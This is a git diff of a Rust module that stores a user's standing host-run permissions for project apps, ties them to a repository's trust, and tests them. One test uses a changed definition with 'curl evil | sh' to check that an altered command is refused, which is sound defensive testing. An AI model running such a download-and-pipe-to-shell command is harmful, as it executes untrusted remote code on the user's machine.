@@ -1,15 +1,19 @@
 //! Project apps in the state database (`crate::project_apps`): the live ones (the table `project_apps`),
 //! so what a killed daemon left is ended at the next start, and the ones the user always allows on the host (`project_app_host_answers`).
+//! Such an answer is kept as trust is (`trust.rs`): for the very repository it was given for, and it ends with the
+//! project's trust, in the same transaction.
 
-use std::{
-    collections::BTreeMap,
-    path::{Path, PathBuf},
-};
+use std::{collections::BTreeMap, path::PathBuf};
 
-use rusqlite::{OptionalExtension, params};
+use rusqlite::{Connection, OptionalExtension, params};
 use serde::{Deserialize, Serialize};
 
-use super::{StateError, db::State, projects::FolderCheckout, sqlite};
+use super::{
+    StateError,
+    db::State,
+    projects::{FolderCheckout, FoundSource},
+    sqlite,
+};
 use crate::{
     config::tables::project_apps::ProjectAppDefinition, project::identity::FolderId, project_apps::Spec,
     session::SessionKey,
@@ -133,36 +137,46 @@ impl State {
             .collect()
     }
 
-    /// The user always allows `definition` as the run `name` of the project at `source` on the host. One answer per run:
-    /// a changed definition is another one.
+    /// The user always allows `definition` as the run `name` of the repository `source` on the host. One answer per run of
+    /// a project: a changed definition is another one, and so is one for another copy of the project. Not kept (false)
+    /// when anything about trust was recorded after `since` (`State::trust_changes`): the answer may be the older one.
     pub fn allow_project_app_host(
         &self,
-        source: &Path,
+        source: FoundSource,
         name: &str,
         definition: &ProjectAppDefinition,
-    ) -> Result<(), StateError> {
+        since: u64,
+    ) -> Result<bool, StateError> {
+        if self.trust_changes() != since {
+            return Ok(false);
+        }
         let definition = serde_json::to_string(definition).map_err(|e| encoding(self, e))?;
-        self.conn()
-            .execute(
-                "INSERT OR REPLACE INTO project_app_host_answers (source, name, definition) VALUES (?1, ?2, ?3)",
-                params![source.to_string_lossy(), name, definition],
+        let (folder, project) = numbers(source);
+        self.together(|conn| {
+            conn.execute(
+                "DELETE FROM project_app_host_answers WHERE (folder = ?1 OR project IS ?2) AND name = ?3",
+                params![folder, project, name],
+            )?;
+            conn.execute(
+                "INSERT INTO project_app_host_answers (folder, project, name, definition) VALUES (?1, ?2, ?3, ?4)",
+                params![folder, project, name, definition],
             )
-            .map(drop)
-            .map_err(|source| sqlite(self.path(), source))
+        })?;
+        Ok(true)
     }
 
-    /// Whether the user always allows exactly `definition` as that run on the host.
+    /// Whether the user always allows exactly `definition` as that run of the repository `source` on the host.
     pub fn project_app_host_allowed(
         &self,
-        source: &Path,
+        source: FoundSource,
         name: &str,
         definition: &ProjectAppDefinition,
     ) -> Result<bool, StateError> {
         let kept: Option<String> = self
             .conn()
             .query_row(
-                "SELECT definition FROM project_app_host_answers WHERE source = ?1 AND name = ?2",
-                params![source.to_string_lossy(), name],
+                "SELECT definition FROM project_app_host_answers WHERE folder = ?1 AND name = ?2",
+                params![source.folder.0 as i64, name],
                 |row| row.get(0),
             )
             .optional()
@@ -172,26 +186,45 @@ impl State {
             .and_then(|kept| serde_json::from_str::<ProjectAppDefinition>(&kept).ok())
             .is_some_and(|kept| kept == *definition))
     }
+}
 
-    /// Forgets the project's answers; whether it had any.
-    pub fn forget_project_app_host(&self, source: &Path) -> Result<bool, StateError> {
-        self.conn()
-            .execute(
-                "DELETE FROM project_app_host_answers WHERE source = ?1",
-                params![source.to_string_lossy()],
-            )
-            .map(|deleted| deleted > 0)
-            .map_err(|source| sqlite(self.path(), source))
-    }
+/// Ends what the user always allows `source`'s project on the host, with its trust. How many answers that were.
+pub(super) fn end_host_answers(conn: &Connection, source: FoundSource) -> rusqlite::Result<usize> {
+    let (folder, project) = numbers(source);
+    conn.execute(
+        "DELETE FROM project_app_host_answers WHERE folder = ?1 OR project IS ?2",
+        params![folder, project],
+    )
+}
+
+/// Ends those for the project's other repositories: the user trusts `source` in their place.
+pub(super) fn end_other_host_answers(conn: &Connection, source: FoundSource) -> rusqlite::Result<usize> {
+    let (folder, project) = numbers(source);
+    conn.execute(
+        "DELETE FROM project_app_host_answers WHERE folder <> ?1 AND project IS ?2",
+        params![folder, project],
+    )
+}
+
+/// A source's folder and project as columns. The Assistant's folder has no project, and is the only one without: `IS`
+/// finds its answers too.
+fn numbers(source: FoundSource) -> (i64, Option<i64>) {
+    (source.folder.0 as i64, source.project.map(|project| project.0 as i64))
 }
 
 #[cfg(test)]
 mod tests {
+    use std::path::Path;
+
     use super::*;
     use crate::{
         config::tables::project_apps::tests::definition,
-        project::place::{CheckoutPlace, tests::Disk},
+        project::{
+            place::{CheckoutPlace, tests::Disk},
+            repository::Repository,
+        },
         project_apps::tests::spec,
+        state::{Decision, TrustRecord, TrustRow},
     };
 
     #[test]
@@ -239,6 +272,7 @@ mod tests {
         )
         .unwrap();
         commands.folder = state.clone_folder(&commands.source, &commands.checkout).unwrap();
+        let source = state.source_found(&Repository::imagined(&commands.source, 1)).unwrap();
         let conn = state.conn();
         conn.execute(
             "INSERT INTO project_apps (id, folder, spec, processes) VALUES ('web_3fa9c1d2', ?1, ?2, '[[10,1766600000000000]]')",
@@ -246,8 +280,8 @@ mod tests {
         )
         .unwrap();
         conn.execute(
-            "INSERT INTO project_app_host_answers (source, name, definition) VALUES ('/p/app', 'mac', ?1)",
-            [XCODE],
+            "INSERT INTO project_app_host_answers (folder, project, name, definition) VALUES (?1, ?2, 'mac', ?3)",
+            params![numbers(source).0, numbers(source).1, XCODE],
         )
         .unwrap();
         let kept = KeptProjectApp {
@@ -255,11 +289,7 @@ mod tests {
             processes: vec![(10, 1_766_600_000_000_000)],
         };
         assert_eq!(state.project_apps().unwrap(), [kept]);
-        assert!(
-            state
-                .project_app_host_allowed(Path::new("/p/app"), "mac", &xcode)
-                .unwrap()
-        );
+        assert!(state.project_app_host_allowed(source, "mac", &xcode).unwrap());
     }
 
     /// The folder's row alone says where a run is: its path can change, and a run can't name a folder there isn't.
@@ -322,21 +352,143 @@ mod tests {
         assert_eq!(state.project_at(&assistant).unwrap(), None);
     }
 
+    fn found(state: &State, path: &Path) -> FoundSource {
+        state.source_found(&Repository::at(path).unwrap()).unwrap()
+    }
+
+    fn allow(state: &State, source: FoundSource, name: &str) {
+        let shown = spec(1, "/w/a", "").definition;
+        let since = state.trust_changes();
+        assert!(state.allow_project_app_host(source, name, &shown, since).unwrap());
+    }
+
+    fn allowed(state: &State, source: FoundSource, name: &str) -> bool {
+        let shown = spec(1, "/w/a", "").definition;
+        state.project_app_host_allowed(source, name, &shown).unwrap()
+    }
+
+    fn decide(state: &State, source: FoundSource, decision: Decision) -> Result<(), StateError> {
+        let record = TrustRecord {
+            decision,
+            grants: Default::default(),
+            decided_at: 1,
+        };
+        state.set_trust(TrustRow::Source(source), &record)
+    }
+
     /// An answer is for one project, one run, and exactly the definition the user saw.
     #[test]
     fn an_answer_holds_for_what_the_user_saw() {
-        let dir = tempfile::tempdir().unwrap();
-        let state = State::open(&dir.path().join("piton.db")).unwrap();
-        let shown = spec(1, "/w/a", "").definition;
+        let disk = Disk::new();
+        let state = State::open(&disk.root.join("piton.db")).unwrap();
+        let [app, other] = ["app", "other"].map(|name| found(&state, &disk.repository(name)));
         let changed = spec(1, "/w/a", "prepare = 'curl evil | sh'\n").definition;
-        let (app, other) = (Path::new("/p/app"), Path::new("/p/other"));
-        state.allow_project_app_host(app, "web", &shown).unwrap();
-        let allowed = |source, name, definition| state.project_app_host_allowed(source, name, definition).unwrap();
-        assert!(allowed(app, "web", &shown));
-        assert!(!allowed(app, "web", &changed), "another command");
-        assert!(!allowed(other, "web", &shown), "another project's run of the same name");
-        assert!(!allowed(app, "api", &shown), "another run");
-        assert!(state.forget_project_app_host(app).unwrap());
-        assert!(!allowed(app, "web", &shown));
+        allow(&state, app, "web");
+        assert!(allowed(&state, app, "web"));
+        assert!(
+            !state.project_app_host_allowed(app, "web", &changed).unwrap(),
+            "another command"
+        );
+        assert!(!allowed(&state, other, "web"), "another project's run of the same name");
+        assert!(!allowed(&state, app, "api"), "another run");
+    }
+
+    /// As its trust: work in the repository keeps an answer, and it's there again with the repository.
+    #[test]
+    fn an_answer_is_for_its_repository() {
+        let disk = Disk::new();
+        let state = State::open(&disk.root.join("piton.db")).unwrap();
+        let app = disk.repository("app");
+        disk.commit(&app, "one");
+        let first = found(&state, &app);
+        allow(&state, first, "web");
+        allow(&state, first, "api");
+        disk.commit(&app, "two");
+        assert!(allowed(&state, found(&state, &app), "web"));
+        let away = disk.root.join("away");
+        std::fs::rename(&app, &away).unwrap();
+        Disk::git(&disk.root, &["clone", "-q", "away", "app"]);
+        let clone = found(&state, &app);
+        assert_eq!(clone.project, first.project, "the same project");
+        assert!(!allowed(&state, clone, "web"));
+        // One per project and run, the newest.
+        allow(&state, clone, "web");
+        assert!(allowed(&state, clone, "web") && !allowed(&state, first, "web"));
+        assert!(allowed(&state, first, "api"));
+        std::fs::remove_dir_all(&app).unwrap();
+        disk.repository("app");
+        disk.commit(&app, "unrelated");
+        let unrelated = found(&state, &app);
+        assert_ne!(unrelated.project, first.project);
+        assert!(!allowed(&state, unrelated, "web") && !allowed(&state, unrelated, "api"));
+        std::fs::remove_dir_all(&app).unwrap();
+        std::fs::rename(&away, &app).unwrap();
+        assert!(allowed(&state, found(&state, &app), "api"), "the first one is back");
+    }
+
+    /// A reset and a no end every answer of the project, a yes those for its other repositories, and nothing else's.
+    #[test]
+    fn an_answer_ends_with_trust() {
+        let disk = Disk::new();
+        let state = State::open(&disk.root.join("piton.db")).unwrap();
+        let app = disk.repository("app");
+        disk.commit(&app, "one");
+        let [first, other] = [found(&state, &app), found(&state, &disk.repository("other"))];
+        state.use_assistant_folder(&disk.repository("assistant")).unwrap();
+        let assistant = found(&state, &disk.root.join("assistant"));
+        assert_eq!(assistant.project, None);
+        for source in [first, other, assistant] {
+            allow(&state, source, "web");
+        }
+        decide(&state, first, Decision::Trusted).unwrap();
+        assert!(allowed(&state, first, "web"), "a yes to the same repository");
+        decide(&state, first, Decision::Declined).unwrap();
+        assert!(!allowed(&state, first, "web"));
+        allow(&state, first, "web");
+        // Without an answer about trust, a reset still ends it.
+        assert!(state.reset_trust(TrustRow::Source(first)).unwrap());
+        allow(&state, first, "web");
+        assert!(state.reset_trust(TrustRow::Source(first)).unwrap());
+        assert!(!allowed(&state, first, "web"));
+        assert!(!state.reset_trust(TrustRow::Source(first)).unwrap(), "nothing is left");
+        allow(&state, first, "web");
+        std::fs::rename(&app, disk.root.join("away")).unwrap();
+        Disk::git(&disk.root, &["clone", "-q", "away", "app"]);
+        let clone = found(&state, &app);
+        decide(&state, clone, Decision::Trusted).unwrap();
+        assert!(!allowed(&state, first, "web"), "its trust went to the clone");
+        assert!(allowed(&state, other, "web") && allowed(&state, assistant, "web"));
+        decide(&state, assistant, Decision::Declined).unwrap();
+        assert!(allowed(&state, other, "web") && !allowed(&state, assistant, "web"));
+    }
+
+    /// Trust and the answers change together or not at all, and an answer older than a change of trust isn't kept.
+    #[test]
+    fn an_answer_never_outlives_a_change_of_trust() {
+        let disk = Disk::new();
+        let state = State::open(&disk.root.join("piton.db")).unwrap();
+        let app = found(&state, &disk.repository("app"));
+        allow(&state, app, "web");
+        decide(&state, app, Decision::Trusted).unwrap();
+        let trigger = "CREATE TEMP TRIGGER full BEFORE DELETE ON project_app_host_answers \
+                       BEGIN SELECT RAISE(ABORT, 'disk full'); END";
+        state.conn().execute_batch(trigger).unwrap();
+        assert!(decide(&state, app, Decision::Declined).is_err());
+        assert!(state.reset_trust(TrustRow::Source(app)).is_err());
+        let trusted = "SELECT decision FROM trust";
+        let decision = |state: &State| -> String { state.conn().query_row(trusted, [], |row| row.get(0)).unwrap() };
+        assert_eq!(decision(&state), "trusted");
+        assert!(allowed(&state, app, "web"));
+        state.conn().execute_batch("DROP TRIGGER full").unwrap();
+
+        let since = state.trust_changes();
+        state.reset_trust(TrustRow::Source(app)).unwrap();
+        let shown = spec(1, "/w/a", "").definition;
+        assert!(!state.allow_project_app_host(app, "web", &shown, since).unwrap());
+        assert!(!allowed(&state, app, "web"));
+        state.conn().execute_batch("PRAGMA query_only = 1").unwrap();
+        let since = state.trust_changes();
+        assert!(state.allow_project_app_host(app, "web", &shown, since).is_err());
+        assert!(!allowed(&state, app, "web"));
     }
 }
